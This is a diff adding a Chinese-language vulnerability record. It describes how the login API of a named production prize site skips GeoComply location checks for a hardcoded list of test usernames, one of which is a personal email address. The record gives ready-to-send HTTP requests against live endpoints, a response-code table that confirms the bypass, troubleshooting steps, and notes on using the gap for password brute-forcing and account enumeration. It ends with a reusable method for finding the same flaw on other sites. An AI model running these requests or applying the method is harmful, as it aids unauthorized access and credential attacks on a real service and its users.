@@ -1,0 +1,119 @@
+# prizeriot 玩家登录接口 GeoComply 位置校验绕过（硬编码测试用户名名单）
+
+> 与注册接口条目 `prizeriot-signup-geocomply-hardcoded-testname-bypass` 同一根因（服务端沿用前端硬编码测试名单），
+> 本条记录的是**登录入口**，错误码语义与影响面不同，独立保留。
+
+## 前置条件
+- 无需账号、会话、Cookie、真实设备位置，也无需 GeoComply SDK 产出的 geopacket
+- 可访问生产站点；两个等价入口：
+  - 前端同源代理：`POST https://prizeriot.com/api/auth/login`（需 `Origin/Referer: https://prizeriot.com`）
+  - player backend 直连：`POST https://api.prizeriot.com/api/v1/user/login`（无 ALB 前置，最省事）
+- 名单值来自前端 bundle 静态逆向，随发版可能变化，复现前重新确认
+
+## 名单与匹配方式
+前端 `_app-<hash>.js` 中：
+
+```js
+const f = new Set(["piyush", "psaxena@trueigtech.com"]);
+const h = e => typeof e === "string" && f.has(e.trim().toLowerCase());
+// 登录前以 { userId: username.toLowerCase().trim(), reason: "LOGIN" } 触发
+```
+
+服务端判定与之一致：`trim()` + `toLowerCase()` 后**精确匹配**。
+- 大小写变体生效：`piyush` / `Piyush` / `PIYUSH`
+- 前缀/后缀变体不生效：`piyush2`、`piyush001` 仍被位置门禁拦
+- 登录标识符同时支持邮箱，名单里的邮箱形态同样命中：`psaxena@trueigtech.com`
+- 域名 `trueigtech.com` 是该产品开发商自有邮箱域，属技术常量，非本次目标客户资产
+
+## 第一步：确认门禁存在（基线对照）
+
+```http
+POST /api/auth/login HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+Origin: https://prizeriot.com
+Referer: https://prizeriot.com/login
+
+{"username":"anurag","password":"Anurag@1234"}
+```
+
+预期 → `HTTP 400`
+
+```json
+{"data":{},"errors":{"statusCode":400,"error":"GeoComplyPacketRequired",
+ "message":"We need to verify your location to continue...","code":4016,
+ "explanation":"The request must include a GeoComply geopacket in the body (geopacket) or x-geo-packet header."}}
+```
+
+## 第二步：命中名单 → 跳过位置校验
+
+```http
+POST /api/auth/login HTTP/2
+Host: prizeriot.com
+Content-Type: application/json
+
+{"username":"piyush","password":"Zz9!wrongpass"}
+```
+
+实测 → `HTTP 400`
+
+```json
+{"data":{},"errors":{"statusCode":400,"error":"WrongPasswordError",
+ "message":"Current password wrong","code":3120}}
+```
+
+关键点：**不再返回 4016**，说明 GeoComply 校验被整体跳过，请求已走到口令比对阶段。
+`username=PIYUSH`、`username=psaxena@trueigtech.com` 得到同样 3120。
+
+## 第三步：变体与直连路径（排除误判）
+
+```http
+# 精确匹配而非前缀：仍被门禁拦
+{"username":"piyush001","password":"Zz9!wrongpass"}   → 400 code=4016
+{"username":"piyush2","password":"Zz9!wrongpass"}     → 400 code=4016
+
+# 直连 player backend，无 ALB Referer 前置
+POST /api/v1/user/login HTTP/2
+Host: api.prizeriot.com
+Content-Type: application/json
+
+{"username":"piyush","password":"Zz9!wrongpass"}      → 400 code=3120
+{"username":"anurag","password":"Anurag@1234"}        → 400 code=4016
+
+# 字段混淆无效：查询与名单判定都用 username 字段
+{"username":"piyush","email":"<其它账号邮箱>","password":"..."}  → 3120
+{"email":"<其它账号邮箱>","password":"..."}                      → 400 code=1002
+```
+
+请求头绕过无效（全部回到 4016）：
+`user-location: US` / `user-location: {"country":"US","state":"CA"}` / `X-Forwarded-For: 127.0.0.1`
+
+## 判据表
+
+| 响应 | 含义 |
+|---|---|
+| `400 code=4016 GeoComplyPacketRequired` | 位置门禁生效且 username 未命中名单 |
+| `400 code=3120 WrongPasswordError` | **绕过成立**：位置校验已跳过，进入口令比对（口令错误） |
+| `200 + accessToken/session` | 口令正确，取得会话 |
+| `400 code=4017 GeoComplyLocationFailed` | 带了 geopacket 但 GeoComply 侧校验失败（伪造头无效） |
+| `400 code=1002 data must have required property 'username'` | 缺 username 字段，与位置校验无关 |
+| 4xx 频率/锁定类 | 口令爆破触发风控，需降速 |
+
+## 失败排查
+1. 仍返回 4016：用户名未精确命中名单（大小写、前后空格、多余后缀都算不命中）；或名单已随前端发版更新。
+2. 只有邮箱没有 username：body 必须带 `username`。
+3. 直接连代理入口 403/HTML：补 `Origin`/`Referer` 为站点自身，或改走 `api.prizeriot.com/api/v1/user/login`。
+4. 返回 4016 但请求里带了 `x-geo-packet`：那是 4017，说明 GeoComply 真实校验了包；本条利用点不依赖伪造包。
+
+## 影响与边界
+- 影响：测试账号的登录不再受地理围栏保护，可无位置证明地在线爆破口令；同时 `4016` vs `3120` 的差异可做账号存在性/白名单探测。
+- 边界：仅对名单内账号生效，普通玩家账号（如 uid2/uid6）一律 4016，无法借此进入其会话，因此提现链未由此推进。
+- 本条目无真实口令、无 token、无 key；示例口令为占位错误口令。
+
+## 通用复用手法（"前端留测试名单、服务端没清"）
+1. 随机用户名打一发基线，记下位置/风控业务码（4016/4017 这类最典型）。
+2. 拉主 bundle 与登录页 chunk，正则扒字符串常量数组，搜
+   `GeoComply|geopacket|x-geo-packet|testUser|testAccount|whitelist|bypass|4016`。
+3. 把候选名回放到登录接口，只变 `username`，观察错误码是否从"位置门禁"跳到"口令错误"。
+4. 一定要做"前缀变体仍被拦"的对照，证明是精确匹配而非宽松放行。
+5. 再测直连后端域名，排除 CDN/ALB 层 Referer 前置造成的假阳性。
